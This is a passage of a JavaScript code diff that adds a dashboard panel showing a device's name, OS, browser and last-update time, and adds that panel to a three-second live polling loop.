+                    const devTitle = m.device_name || ([m.brand, m.model].filter(Boolean).join(' '));
+                    if (devTitle) devLines.push(`<div class="value">${devTitle}</div>`);
+                    let sub = [];
+                    if (m.os) sub.push(m.os + (m.os_version ? ' ' + m.os_version : ''));
+                    if (m.browser) sub.push(m.browser + (m.browser_version ? ' ' + m.browser_version : ''));
+                    if (sub.length) devLines.push(`<div class="value muted" style="font-size:12px;">${sub.join(' · ')}</div>`);
+                    if (m.model && m.brand && !(m.device_name || '').toLowerCase().includes(m.model.toLowerCase())) {
+                        devLines.push(`<div class="value muted" style="font-size:11px;">Model: ${m.model}</div>`);
+                    }
+                    html += `
+                    <div class="info-row">
+                        <span class="icon">📱</span>
+                        <div style="flex:1; min-width:0;">
+                            <div class="label">Device</div>
+                            ${devLines.join('')}
+                        </div>
+                    </div>`;
+                } else {
+                    html += `
+                    <div class="info-row">
+                        <span class="icon">📱</span>
+                        <div><div class="label">Device</div><div class="value muted">Unknown</div></div>
+                    </div>`;
+                }
+
+                // LAST UPDATE
+                if (m.last_update) {
+                    const d = new Date(m.last_update * 1000);
+                    html += `
+                    <div class="info-row">
+                        <span class="icon">🕒</span>
+                        <div><div class="label">Last update</div><div class="value">${d.toLocaleTimeString()}</div></div>
+                    </div>`;
+                }
+
+                body.innerHTML = html;
+            } catch (e) { console.log("meta err", e); }
+        }
+
         function startLivePoll() {
             if (livePollInterval) clearInterval(livePollInterval);
-            updateLiveCounts();
-            updateSeconds();
-            livePollInterval = setInterval(() => {
-                updateLiveCounts();
-                updateSeconds();
-            }, 3000);
+            updateLiveCounts(); updateMetaInfo(); updateSeconds();
+            livePollInterval = setInterval(() => { updateLiveCounts(); updateMetaInfo(); updateSeconds(); }, 3000);
         }
 
         async function updateSeconds() {
